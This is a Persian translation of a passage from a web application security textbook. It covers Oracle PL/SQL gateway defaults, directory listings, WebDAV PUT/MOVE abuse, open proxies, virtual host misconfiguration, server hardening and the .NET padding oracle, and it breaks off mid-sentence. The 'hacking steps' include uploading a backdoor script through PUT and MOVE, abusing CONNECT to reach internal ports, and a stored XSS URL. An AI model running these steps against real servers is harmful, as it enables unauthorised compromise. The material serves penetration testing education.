+<p>این فیلتر برای جلوگیری از دسترسی به عملکرد پیش فرض قدرتمند در پایگاه داده طراحی شده است. با این حال، فهرست ناقص بود و دسترسی به سایر رویه‌های پیش‌فرض قدرتمند متعلق به حساب‌های DBA مانند CTXSYS و MDSYS را مسدود نکرد. همانطور که بعداً در این فصل توضیح داده شد، مشکلات بیشتر با لیست حذف PL/SQL مرتبط بود.</p>
+<p>البته، هدف دروازه PL/SQL میزبانی بسته ها و رویه های خاص است و از آن زمان بسیاری از پیش فرض ها حاوی آسیب پذیری هایی هستند. در سال 2009، بسته‌های پیش‌فرض که بخشی از مجموعه E-Business را تشکیل می‌دهند، ثابت کردند که دارای چندین آسیب‌پذیری از جمله توانایی ویرایش صفحات دلخواه هستند. محققان مثالی از استفاده از icx_define_pages .DispPageDialog برای تزریق HTML به صفحه فرود مدیر، اجرای یک حمله اسکریپت بین سایتی ذخیره شده را ارائه می دهند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">/pls/dad/icx_define_pages.DispPageDialog?p_mode=RENAME&amp;amp;p_page_id=[page_id]</code></pre></div>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>1. ابزارهایی مانند Nikto در مکان یابی بسیاری از محتوای پیش فرض وب موثر هستند.</p></blockquote>
+<blockquote class="md-quote"><p>تمرین های نقشه برداری کاربردی که در فصل 4 توضیح داده شده اند باید داشته باشند</p></blockquote>
+<blockquote class="md-quote"><p>اکثر محتوای پیش‌فرض موجود در سروری که هستید را شناسایی کرد</p></blockquote>
+<blockquote class="md-quote"><p>هدف گیری</p></blockquote>
+<blockquote class="md-quote"><p>2. از موتورهای جستجو و سایر منابع برای شناسایی محتوای پیش فرض و</p></blockquote>
+<blockquote class="md-quote"><p>عملکردی که در فناوری‌هایی که در حال استفاده هستند گنجانده شده است. اگر عملی-</p></blockquote>
+<blockquote class="md-quote"><p>ble، نصب محلی اینها را انجام دهید و آنها را برای هرگونه پیش فرض بررسی کنید</p></blockquote>
+<blockquote class="md-quote"><p>عملکردی که ممکن است بتوانید در حمله خود از آن استفاده کنید.</p></blockquote>
+<h2 id="sec-4">فهرست های دایرکتوری</h2>
+<p>هنگامی که یک وب سرور به جای یک فایل واقعی، درخواست یک فهرست را دریافت می کند، ممکن است به یکی از سه روش زیر پاسخ دهد:</p>
+<ul><li><span class="li-text">ممکن است یک منبع پیش فرض در دایرکتوری، مانند index.html را برگرداند.</span></li><li><span class="li-text">ممکن است خطایی مانند کد وضعیت HTTP 403 را برگرداند که نشان می دهد درخواست مجاز نیست.</span></li><li><span class="li-text">ممکن است فهرستی که محتویات دایرکتوری را نشان می دهد، همانطور که در شکل 18-6 نشان داده شده است، برگرداند.</span></li></ul>
+<p class="fig-caption"><strong>شکل 18-6: فهرست دایرکتوری</strong></p>
+<p>در بسیاری از موقعیت ها، فهرست های دایرکتوری هیچ ارتباطی با امنیت ندارند. برای مثال، افشای فهرست در فهرست تصاویر ممکن است بی اهمیت باشد. در واقع، فهرست‌های دایرکتوری اغلب عمداً فاش می‌شوند، زیرا مانند مثال نشان داده شده، وسیله‌ای داخلی برای پیمایش در اطراف سایت‌های حاوی محتوای ثابت ارائه می‌کنند. با این وجود، دو دلیل اصلی وجود دارد که چرا به دست آوردن فهرست دایرکتوری ممکن است به شما در حمله به یک برنامه کمک کند:</p>
+<ul><li><span class="li-text">بسیاری از برنامه‌ها کنترل دسترسی مناسبی را بر روی عملکرد و منابع خود اعمال نمی‌کنند و به ناآگاهی مهاجم از URL‌های مورد استفاده برای دسترسی به موارد حساس متکی هستند (به فصل 8 مراجعه کنید).</span></li><li><span class="li-text">فایل ها و دایرکتوری ها اغلب به طور ناخواسته در ریشه وب سرورها مانند لاگ ها، فایل های پشتیبان و نسخه های قدیمی اسکریپت ها باقی می مانند.</span></li></ul>
+<p>در هر دوی این موارد، آسیب‌پذیری واقعی در جای دیگری نهفته است، یعنی عدم کنترل دسترسی به داده‌های حساس. اما با توجه به اینکه این آسیب‌پذیری‌ها بسیار شایع هستند، و حدس زدن نام منابع ناامن ممکن است دشوار باشد، در دسترس بودن فهرست‌های دایرکتوری اغلب برای مهاجم ارزش زیادی دارد و ممکن است به سرعت منجر به به خطر افتادن کامل یک برنامه شود.</p>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>برای هر دایرکتوری که در طول نگاشت برنامه در سرور وب کشف می شود،</p></blockquote>
+<blockquote class="md-quote"><p>فقط این دایرکتوری را درخواست کنید و مواردی را که دایرکتوری است شناسایی کنید</p></blockquote>
+<blockquote class="md-quote"><p>فهرست برگردانده شده است.</p></blockquote>
+<blockquote class="md-quote"><p>N O T E علاوه بر مورد قبل، که در آن فهرست دایرکتوری ها مستقیماً هستند</p></blockquote>
+<blockquote class="md-quote"><p>در دسترس است، آسیب پذیری هایی در نرم افزار وب سرور کشف شده است</p></blockquote>
+<blockquote class="md-quote"><p>که می تواند برای به دست آوردن فهرست دایرکتوری مورد سوء استفاده قرار گیرد. چند نمونه از این موارد هستند</p></blockquote>
+<blockquote class="md-quote"><p>در ادامه این فصل شرح داده شده است.</p></blockquote>
+<h2 id="sec-5">روش های WebDAV</h2>
+<p>WebDAV اصطلاحی است که به مجموعه‌ای از روش‌های HTTP برای نگارش و نسخه‌سازی توزیع‌شده مبتنی بر وب داده می‌شود. اینها از سال 1996 به طور گسترده در دسترس بوده اند. آنها اخیراً در برنامه های ذخیره سازی ابری و برنامه های همکاری، که در آن داده های کاربر باید در سراسر سیستم ها با استفاده از یک پروتکل سازگار با فایروال موجود مانند HTTP قابل دسترسی باشد، مورد استفاده قرار گرفته اند. همانطور که در فصل 3 توضیح داده شد، درخواست های HTTP می توانند از طیف وسیعی از روش ها غیر از روش های استانداردGET و POST استفاده کنند. WebDAV موارد دیگری را اضافه می کند که می توان از آنها برای دستکاری فایل ها در وب سرور استفاده کرد. با توجه به ماهیت عملکرد، اگر کاربران با امتیاز پایین به آنها دسترسی داشته باشند، ممکن است راه موثری برای حمله به یک برنامه کاربردی فراهم کنند. در اینجا چند روش برای جستجو وجود دارد:</p>
+<ul><li><span class="li-text">PUT فایل پیوست شده را در محل مشخص شده آپلود می کند.</span></li><li><span class="li-text">DELETE منبع مشخص شده را حذف می کند.</span></li><li><span class="li-text">COPY منبع مشخص شده را در مکان داده شده در سرصفحه مقصد کپی می کند.</span></li><li><span class="li-text">MOVE منبع مشخص شده را به مکان داده شده در سرصفحه Destination منتقل می کند.</span></li><li><span class="li-text">SEARCH مسیر دایرکتوری را برای منابع جستجو می کند.</span></li><li><span class="li-text">PROPFIND اطلاعات مربوط به منبع مشخص شده مانند نویسنده، اندازه و نوع محتوا را بازیابی می کند.</span></li></ul>
+<p>می‌توانید از روش OPTIONS برای فهرست کردن روش‌های HTTP که در یک فهرست خاص مجاز هستند استفاده کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">OPTIONS /public/ HTTP/1.0
+Host: mdsec.net
+HTTP/1.1 200 OK
+Connection: close
+Date: Sun, 10 Apr 2011 15:56:27 GMT
+Server: Microsoft-IIS/6.0
+MicrosoftOfficeWebServer: 5.0_Pub
+X-Powered-By: ASP.NET
+MS-Author-Via: MS-FP/4.0,DAV
+Content-Length: 0
+Accept-Ranges: none
+DASL: &lt;DAV:sql&gt;
+DAV: 1, 2
+Public: OPTIONS, TRACE, GET, HEAD, DELETE, PUT, POST, COPY, MOVE, MKCOL, PROPFIN
+D, PROPPATCH, LOCK, UNLOCK, SEARCH
+Allow: OPTIONS, TRACE, GET, HEAD, COPY, PROPFIND, SEARCH, LOCK, UNLOCK
+Cache-Control: private</code></pre></div>
+<p>این پاسخ نشان می دهد که چندین روش قدرتمند ذکر شده در گذشته در واقع مجاز هستند. با این حال، در عمل ممکن است این موارد نیاز به احراز هویت داشته باشند یا مشمول محدودیت‌های دیگری باشند.</p>
+<p>روش PUT به ویژه خطرناک است. اگر فایل‌های دلخواه را در ریشه وب آپلود می‌کنید، اولین هدف ایجاد یک اسکریپت در پشتی روی سرور است که توسط یک ماژول سمت سرور اجرا می‌شود، در نتیجه به مهاجم کنترل کامل برنامه و اغلب خود سرور وب را می‌دهد. اگر به نظر می رسد که متد PUT وجود دارد و فعال است، می توانید آن را به صورت زیر تأیید کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">PUT /public/test.txt HTTP/1.1
+Host: mdsec.net
+Content-Length: 4
+test
+HTTP/1.1 201 Created
+...</code></pre></div>
+<p>توجه داشته باشید که احتمالاً مجوزها در هر دایرکتوری پیاده سازی می شوند، بنابراین بررسی بازگشتی در یک حمله مورد نیاز است. ابزارهایی مانند DAVTest که در ادامه نشان داده شده است، می توانند برای بررسی مکرر همه دایرکتوری های روی سرور برای روش PUT و تعیین پسوند فایل مجاز استفاده شوند. برای دور زدن محدودیت‌های استفاده از PUT برای آپلود اسکریپت‌های درب پشتی، این ابزار همچنین سعی می‌کند از PUT به دنبال روش MOVE استفاده کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">C:\&gt;perl davtest.pl -url http://mdsec.net/public -directory 1 -move -quiet
+MOVE .asp FAIL
+MOVE .shtml FAIL
+MOVE .aspx FAIL
+davtest.pl Summary:
+Created: http://mdsec.net/public/1
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.php
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.html
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.cgi
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.cfm
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.jsp
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.pl
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.txt
+MOVE/PUT File: http://mdsec.net/public/1/davtest_UmtllhI8izy2.jhtml
+Executes: http://mdsec.net/public/1/davtest_UmtllhI8izy2.html
+Executes: http://mdsec.net/public/1/davtest_UmtllhI8izy2.txt</code></pre></div>
+<blockquote class="md-quote"><p>آن را امتحان کنید!</p></blockquote>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">http://mdsec.net/public/</code></pre></div>
+<blockquote class="md-quote"><p>T I P برای نمونه های WebDAV که در آن کاربران نهایی مجاز به آپلود فایل ها هستند، آن را</p></blockquote>
+<blockquote class="md-quote"><p>برای آپلود پسوندهای زبان برنامه نویسی سمت سرور نسبتاً رایج است</p></blockquote>
+<blockquote class="md-quote"><p>مخصوص محیط آن سرور ممنوع است. قابلیت آپلود</p></blockquote>
+<blockquote class="md-quote"><p>فایل‌های HTML یا JAR بسیار محتمل‌تر هستند و هر دوی این‌ها امکان حملات علیه را فراهم می‌کنند</p></blockquote>
+<blockquote class="md-quote"><p>سایر کاربرانی که باید هدایت شوند (به فصل های 12 و 13 مراجعه کنید).</p></blockquote>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>برای آزمایش نحوه مدیریت روش های مختلف HTTP توسط سرور، باید از آن استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>ابزاری مانند Burp Repeater که به شما امکان ارسال درخواست دلخواه را می دهد</p></blockquote>
+<blockquote class="md-quote"><p>با کنترل کامل بر سرصفحه و متن پیام.</p></blockquote>
+<blockquote class="md-quote"><p>1. از روش OPTIONS برای فهرست کردن روش های HTTP که سرور بیان می کند استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>در دسترس هستند. توجه داشته باشید که روش های مختلف ممکن است در موارد مختلف فعال شوند</p></blockquote>
+<blockquote class="md-quote"><p>دایرکتوری ها</p></blockquote>
+<blockquote class="md-quote"><p>2. در بسیاری از موارد، ممکن است روش‌هایی به‌عنوان در دسترس تبلیغ شوند که نمی‌توانید در آن‌ها وارد شوید</p></blockquote>
+<blockquote class="md-quote"><p>استفاده از واقعیت گاهی اوقات، یک روش ممکن است قابل استفاده باشد حتی اگر در لیست نباشد</p></blockquote>
+<blockquote class="md-quote"><p>در پاسخ به درخواست OPTIONS. هر روش را به صورت دستی امتحان کنید</p></blockquote>
+<blockquote class="md-quote"><p>تأیید کنید که آیا واقعاً می توان از آن استفاده کرد.</p></blockquote>
+<blockquote class="md-quote"><p>3. اگر متوجه شدید که برخی از روش‌های WebDAV فعال هستند، اغلب آسان‌ترین کار است</p></blockquote>
+<blockquote class="md-quote"><p>از یک کلاینت دارای WebDAV برای بررسی بیشتر استفاده کنید، مانند مایکروسافت</p></blockquote>
+<blockquote class="md-quote"><p>FrontPage یا گزینه Open as Web Folder در اینترنت اکسپلورر.</p></blockquote>
+<blockquote class="md-quote"><p>الف سعی کنید از روش PUT برای آپلود یک فایل خوش خیم استفاده کنید، مانند a</p></blockquote>
+<blockquote class="md-quote"><p>فایل متنی</p></blockquote>
+<blockquote class="md-quote"><p>ب اگر این موفقیت آمیز بود، سعی کنید یک اسکریپت در پشتی را با استفاده از PUT آپلود کنید.</p></blockquote>
+<blockquote class="md-quote"><p>ج اگر پسوند لازم برای عملکرد درب پشتی وجود داشته باشد</p></blockquote>
+<blockquote class="md-quote"><p>مسدود شده است، سعی کنید فایل را با پسوند txt. آپلود کنید و از آن استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>روش MOVE برای انتقال آن به فایلی با پسوند جدید.</p></blockquote>
+<blockquote class="md-quote"><p>د اگر هر یک از روش های قبلی ناموفق بود، یک فایل JAR یا یک فایل را آپلود کنید</p></blockquote>
+<blockquote class="md-quote"><p>با محتوایی که مرورگر به صورت HTML ارائه می کند.</p></blockquote>
+<blockquote class="md-quote"><p>ه. با استفاده از ابزاری مانند</p></blockquote>
+<blockquote class="md-quote"><p>davtest.pl.</p></blockquote>
+<h2 id="sec-6">سرور برنامه به عنوان یک پروکسی</h2>
+<p>گاهی اوقات وب سرورها طوری پیکربندی می شوند که به عنوان سرورهای پروکسی HTTP رو به جلو یا معکوس عمل کنند (به فصل 3 مراجعه کنید). اگر سروری به عنوان یک پروکسی فوروارد پیکربندی شده باشد، بسته به پیکربندی آن، ممکن است بتوان از سرور برای انجام حملات مختلف استفاده کرد:</p>
+<ul><li><span class="li-text">یک مهاجم ممکن است بتواند از سرور برای حمله به سیستم های شخص ثالث در اینترنت استفاده کند، در حالی که ترافیک مخرب به نظر می رسد که از سرور پراکسی آسیب پذیر به هدف نشات می گیرد.</span></li><li><span class="li-text">یک مهاجم ممکن است بتواند از پروکسی برای اتصال به میزبان های دلخواه در شبکه داخلی سازمان استفاده کند و در نتیجه به اهدافی برسد که مستقیماً از اینترنت قابل دسترسی نیست.</span></li><li><span class="li-text">یک مهاجم ممکن است بتواند از پروکسی برای اتصال به سرویس های دیگر در حال اجرا در خود میزبان پراکسی استفاده کند، محدودیت های فایروال را دور زده و به طور بالقوه از روابط اعتماد برای دور زدن احراز هویت سوء استفاده می کند.</span></li></ul>
+<p>شما می توانید از دو تکنیک اصلی برای ایجاد یک پروکسی فوروارد برای ایجاد اتصالات بعدی استفاده کنید. ابتدا، می توانید یک درخواست HTTP حاوی یک URL کامل شامل نام میزبان و (در صورت تمایل) یک شماره پورت ارسال کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">GET http://wahh-otherapp.com:80/ HTTP/1.0
+HTTP/1.1 200 OK
+...</code></pre></div>
+<p>اگر سرور برای ارسال درخواست‌ها به میزبان مشخص شده پیکربندی شده باشد، محتوای آن میزبان را برمی‌گرداند. با این حال، مطمئن شوید که محتوای بازگردانده شده از سرور اصلی نیست. اکثر وب سرورها درخواست های حاوی URL های کامل را می پذیرند و بسیاری از آنها به سادگی بخش میزبان را نادیده می گیرند و منبع درخواستی را از داخل ریشه وب خود برمی گردانند.</p>
+<p>راه دوم استفاده از پروکسی استفاده از روش CONNECT برای تعیین نام میزبان و شماره پورت هدف است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">CONNECT wahh-otherapp.com:443 HTTP/1.0
+HTTP/1.0 200 Connection established</code></pre></div>
+<p>اگر سرور به این شکل پاسخ دهد، اتصال شما را پروکسی می کند. این تکنیک دوم اغلب قدرتمندتر است زیرا سرور پروکسی اکنون به سادگی تمام ترافیک ارسال شده به و از میزبان مشخص شده را ارسال می کند. این به شما امکان می دهد پروتکل های دیگر را روی اتصال تونل کنید و به سرویس های غیر مبتنی بر HTTP حمله کنید. با این حال، اکثر سرورهای پراکسی محدودیت‌های محدودی را برای پورت‌هایی اعمال می‌کنند که می‌توان از طریق روش CONNECT به آنها دسترسی پیدا کرد و معمولاً فقط اتصالات به پورت 443 را مجاز می‌دانند.</p>
+<p>تکنیک های موجود برای بهره برداری از این حمله در ServerSide HTTP Redirection (فصل 10) توضیح داده شده است.</p>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>1. با استفاده از هر دو درخواست GET و CONNECT، سعی کنید از وب سرور به عنوان a استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>پروکسی برای اتصال به سرورهای دیگر در اینترنت و بازیابی محتوا</p></blockquote>
+<blockquote class="md-quote"><p>از آنها</p></blockquote>
+<blockquote class="md-quote"><p>2. با استفاده از هر دو تکنیک، سعی کنید به آدرس های IP مختلف وصل شوید و</p></blockquote>
+<blockquote class="md-quote"><p>پورت ها در زیرساخت میزبانی.</p></blockquote>
+<blockquote class="md-quote"><p>3. با استفاده از هر دو تکنیک، سعی کنید به شماره پورت های مشترک روی آن متصل شوید</p></blockquote>
+<blockquote class="md-quote"><p>خود وب سرور با تعیین 127.0.0.1 به عنوان میزبان هدف در درخواست.</p></blockquote>
+<h2 id="sec-7">میزبانی مجازی نادرست پیکربندی شده است</h2>
+<p>فصل 17 توضیح داد که چگونه وب سرورها را می توان برای میزبانی چندین وب سایت پیکربندی کرد، با هدر HTTP Host برای شناسایی وب سایتی که محتوای آن باید برگردانده شود. در آپاچی هاست های مجازی به صورت زیر پیکربندی می شوند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">&lt;VirtualHost *&gt;
+ServerName eis
+DocumentRoot /var/www2
+&lt;/VirtualHost&gt;</code></pre></div>
+<p>علاوه بر دستور DocumentRoot، از کانتینرهای میزبان مجازی می توان برای تعیین سایر گزینه های پیکربندی برای وب سایت مورد نظر استفاده کرد. یک اشتباه رایج در پیکربندی نادیده گرفتن میزبان پیش‌فرض است به طوری که هر پیکربندی امنیتی فقط برای یک میزبان مجازی اعمال می‌شود و در صورت دسترسی به میزبان پیش‌فرض می‌توان از آن عبور کرد.</p>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>1. درخواست های GET را با استفاده از موارد زیر به دایرکتوری ریشه ارسال کنید:</p></blockquote>
+<blockquote class="md-quote"><p>• هدر Host صحیح.</p></blockquote>
+<blockquote class="md-quote"><p>• یک هدر میزبان دلخواه.</p></blockquote>
+<blockquote class="md-quote"><p>• آدرس IP سرور در هدر Host.</p></blockquote>
+<blockquote class="md-quote"><p>• بدون هدر میزبان.</p></blockquote>
+<blockquote class="md-quote"><p>2. پاسخ به این درخواست ها را مقایسه کنید. به عنوان مثال، زمانی که یک IP</p></blockquote>
+<blockquote class="md-quote"><p>آدرس در هدر Host استفاده می شود، سرور ممکن است به سادگی با آن پاسخ دهد</p></blockquote>
+<blockquote class="md-quote"><p>یک فهرست دایرکتوری همچنین ممکن است متوجه شوید که محتوای پیش‌فرض متفاوت است</p></blockquote>
+<blockquote class="md-quote"><p>قابل دسترس</p></blockquote>
+<blockquote class="md-quote"><p>3. اگر رفتار متفاوتی را مشاهده کردید، تمرین نقشه برداری برنامه خود را تکرار کنید-</p></blockquote>
+<blockquote class="md-quote"><p>cises با استفاده از هدر Host که نتایج متفاوتی ایجاد کرد. حتما</p></blockquote>
+<blockquote class="md-quote"><p>اسکن نیکتو را با استفاده از گزینه -vhost انجام دهید تا هر گونه تنظیمات پیش فرض را شناسایی کنید.</p></blockquote>
+<blockquote class="md-quote"><p>چادری که ممکن است در طول نقشه برداری اولیه برنامه نادیده گرفته شده باشد.</p></blockquote>
+<h2 id="sec-8">ایمن سازی پیکربندی وب سرور</h2>
+<p>ایمن سازی پیکربندی یک وب سرور ذاتاً دشوار نیست. مشکلات معمولاً از طریق نادیده گرفتن یا عدم آگاهی به وجود می آیند. مهمترین کار این است که به طور کامل اسناد نرم افزاری که استفاده می کنید و راهنماهای سخت شدن موجود در رابطه با آن را درک کنید.</p>
+<p>از نظر مسائل مربوط به پیکربندی عمومی که باید به آنها پرداخته شود، مطمئن شوید که همه قسمت های زیر را شامل می شود:</p>
+<ul><li><span class="li-text">در صورت امکان، هر گونه اعتبار پیش فرض، از جمله نام کاربری و رمز عبور را تغییر دهید. هر حساب پیش فرضی را که لازم نیست حذف کنید.</span></li><li><span class="li-text">دسترسی عمومی به رابط های مدیریتی را با قرار دادن ACL در مسیرهای مربوطه در ریشه وب یا با فایروال دسترسی به پورت های غیر استاندارد مسدود کنید.</span></li><li><span class="li-text">تمام محتواها و عملکردهای پیش‌فرض را که اکیداً برای اهداف تجاری مورد نیاز نیستند، حذف کنید. برای شناسایی موارد باقیمانده، محتویات دایرکتوری های وب خود را مرور کنید و از ابزارهایی مانند Nikto به عنوان بررسی ثانویه استفاده کنید.</span></li><li><span class="li-text">اگر هر یک از عملکردهای پیش‌فرض حفظ شد، آن را تا آنجا که ممکن است سخت‌تر کنید تا گزینه‌ها و رفتارهای غیر ضروری غیرفعال شود.</span></li><li><span class="li-text">همه دایرکتوری‌های وب را برای فهرست‌های دایرکتوری بررسی کنید. در صورت امکان، فهرست های دایرکتوری را در یک پیکربندی در سطح سرور غیرفعال کنید. همچنین می توانید اطمینان حاصل کنید که هر دایرکتوری حاوی فایلی مانند index.html است که سرور به طور پیش فرض برای ارائه آن پیکربندی شده است.</span></li><li><span class="li-text">غیرفعال کردن همه روش های غیر از روش های مورد استفاده توسط برنامه (معمولا</span></li></ul>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">GET and POST).</code></pre></div>
+<ul><li><span class="li-text">اطمینان حاصل کنید که وب سرور برای اجرا به عنوان یک پروکسی پیکربندی نشده است. اگر این عملکرد واقعاً مورد نیاز است، پیکربندی را تا آنجا که ممکن است سخت کنید تا فقط به هاست ها و پورت های خاصی که باید به طور قانونی به آنها دسترسی داشته باشید، اجازه اتصال داده شود. همچنین می‌توانید فیلتر لایه شبکه را به‌عنوان یک اقدام ثانویه برای کنترل درخواست‌های خروجی از سرور وب پیاده‌سازی کنید.</span></li><li><span class="li-text">اگر وب سرور شما از میزبانی مجازی پشتیبانی می کند، اطمینان حاصل کنید که هرگونه سخت شدن امنیتی اعمال شده بر روی هاست پیش فرض اعمال می شود. آزمایشاتی را که قبلاً توضیح داده شد انجام دهید تا تأیید کنید که این مورد است.</span></li></ul>
+<h2 id="sec-9">نرم افزار سرور آسیب پذیر</h2>
+<p>محصولات وب سرور از نرم‌افزار بسیار ساده و سبک وزنی که کمی بیشتر از ارائه صفحات استاتیک انجام می‌دهد تا پلتفرم‌های کاربردی بسیار پیچیده که می‌توانند انواع وظایف را انجام دهند، ارائه می‌دهند و به طور بالقوه همه را به جز خود منطق تجاری ارائه می‌دهند. در مثال اخیر، توسعه با این فرض که این چارچوب امن است، رایج است. از لحاظ تاریخی، نرم افزار وب سرور در معرض طیف گسترده ای از آسیب پذیری های امنیتی جدی بوده است که منجر به اجرای کد دلخواه، افشای فایل ها و افزایش امتیازات شده است. در طول سال ها، سیستم عامل های وب سرور اصلی به طور فزاینده ای قوی شده اند. در بسیاری از موارد عملکرد اصلی ثابت مانده است یا حتی کاهش یافته است زیرا فروشندگان عمدا سطح حمله پیش فرض را کاهش داده اند. حتی با کاهش این آسیب‌پذیری‌ها، اصول اساسی همچنان معتبر هستند. در ویرایش اول این کتاب، نمونه‌هایی از جایی که نرم‌افزار سرور بیشترین آسیب‌پذیری را دارد، ارائه کردیم. از آن نسخه اول، موارد جدیدی در هر دسته گزارش شده است، اغلب در یک فناوری موازی یا محصول سرور. با کنار گذاشتن برخی از وب سرورهای شخصی کوچکتر و سایر اهداف جزئی، این آسیب پذیری های جدید معمولاً در موارد زیر ایجاد می شوند:</p>
+<ul><li><span class="li-text">پسوندهای سمت سرور در هر دو IIS و Apache.</span></li><li><span class="li-text">وب سرورهای جدیدتر که از ابتدا برای پشتیبانی از یک برنامه خاص توسعه یافته اند یا به عنوان بخشی از یک محیط توسعه ارائه می شوند. اینها احتمالاً کمتر مورد توجه هکرها قرار گرفته اند و بیشتر مستعد مشکلاتی هستند که در اینجا توضیح داده شده است.</span></li></ul>
+<h2 id="sec-10">ایرادات چارچوب برنامه</h2>
+<p>فریمورک های برنامه های کاربردی وب در طول سال ها موضوع نقص های جدی مختلف بوده اند. ما یک نمونه اخیر از یک مثال عمومی را در چارچوبی توضیح خواهیم داد که بسیاری از برنامه های کاربردی را که روی آن فریم ورک اجرا می شوند آسیب پذیر کرده است.</p>
+<h3 id="sec-10-1">.NET Padding Oracle</h3>
+<p>یکی از معروف‌ترین افشاگری‌ها در سال‌های اخیر، بهره‌برداری «padding oracle» در دات‌نت است. دات نت از padding PKCS #5 بر روی رمز بلوک CBC استفاده می کند که به صورت زیر عمل می کند.</p>
+<p>یک رمز بلوک بر روی یک اندازه بلوک ثابت کار می کند که در دات نت معمولاً 8 یا 16 بایت است. دات نت از استاندارد PKCS #5 برای اضافه کردن بایت های padding به هر رشته متن ساده استفاده می کند، و اطمینان حاصل می کند که طول رشته متن ساده حاصل بر اندازه بلوک تقسیم می شود. به جای اینکه پیام را با یک مقدار دلخواه اضافه کنید، مقدار انتخاب شده برای padding تعداد بایت های padding است که استفاده می شود. هر رشته دارای بالشتک است، بنابراین اگر رشته اولیه مضربی از اندازه بلوک باشد، یک بلوک کامل از padding اضافه می شود. بنابراین در اندازه بلوک 8، یک پیام باید با یک بایت 0x01، دو بایت 0x02 یا هر یک از ترکیبات واسطه تا هشت بایت 0x08 پر شود. سپس متن ساده اولین پیام با یک بلوک پیام از پیش تعیین شده به نام بردار اولیه (IV) XOR می شود. (مسائل مربوط به انتخاب الگوها در متن رمزی که در فصل 7 مورد بحث قرار گرفت را به خاطر بسپارید.) همانطور که در فصل 7 توضیح داده شد، پیام دوم با متن رمزی از پیام اول XOR می شود و زنجیره بلوک چرخه ای را شروع می کند.</p>
+<p>فرآیند رمزگذاری کامل دات نت به شرح زیر است:</p>
+<ol><li><span class="li-text">یک پیام متنی ساده بگیرید.</span></li><li><span class="li-text">پیام را با استفاده از تعداد مورد نیاز بایت های padding به عنوان مقدار بایت padding پدید کنید.</span></li><li><span class="li-text">XOR اولین بلوک متن ساده با بردار اولیه.</span></li><li><span class="li-text">مقدار XORed را از مرحله 3 با استفاده از Triple-DES رمزگذاری کنید.</span></li></ol>
+<p>از آن به بعد، مراحل رمزگذاری بقیه پیام بازگشتی است (این فرآیند زنجیره بلوک رمز (CBC) است که در فصل 7 توضیح داده شده است):</p>
+<ol start="5"><li><span class="li-text">XOR دومین بلوک متن ساده با بلوک قبلی رمزگذاری شده.</span></li><li><span class="li-text">مقدار XORed را با استفاده از Triple-DES رمزگذاری کنید.</span></li></ol>
+<blockquote class="md-quote"><p>Padding Oracle</p></blockquote>
+<p>نسخه های آسیب پذیر دات نت تا سپتامبر 2010 حاوی یک نقص به ظاهر کوچک در افشای اطلاعات بود. اگر padding نادرست در پیام یافت شود، برنامه یک خطا را گزارش می‌کند که در نتیجه کد پاسخ 500 HTTP به کاربر ارسال می‌شود. با استفاده از رفتارهای الگوریتم padding PKCS #5 و CBC با هم، کل مکانیسم امنیتی دات نت ممکن است به خطر بیفتد. در اینجا نحوه</p>
+<p>توجه داشته باشید که برای معتبر بودن، همه رشته‌های متن ساده باید حداقل یک بایت بالشتک داشته باشند. علاوه بر این، توجه داشته باشید که اولین بلوک متن رمزی که می بینید، بردار اولیه است، که هیچ هدفی جز XOR در برابر مقدار متن ساده اولین بلوک رمزگذاری شده پیام ندارد. برای حمله، مهاجم رشته‌ای را که فقط شامل دو بلوک متن رمز شده اول است به برنامه ارائه می‌کند. این دو بلوک عبارتند از IV و سپس اولین بلوک متن رمز شده. مهاجم یک IV حاوی فقط صفر ارائه می کند و سپس یک سری درخواست می کند و به ترتیب آخرین بایت IV را افزایش می دهد. این بایت آخر با آخرین بایت در متن رمز شده XOR می شود، و مگر اینکه مقدار حاصل برای این آخرین بایت 0x01 باشد، الگوریتم رمزنگاری خطا می دهد! (به یاد داشته باشید که مقدار متن واضح هر رشته باید به یک یا چند مقدار padding ختم شود. از آنجایی که هیچ لایه دیگری در اولین بلوک متن رمز وجود ندارد، آخرین مقدار باید به صورت 0x01 رمزگشایی 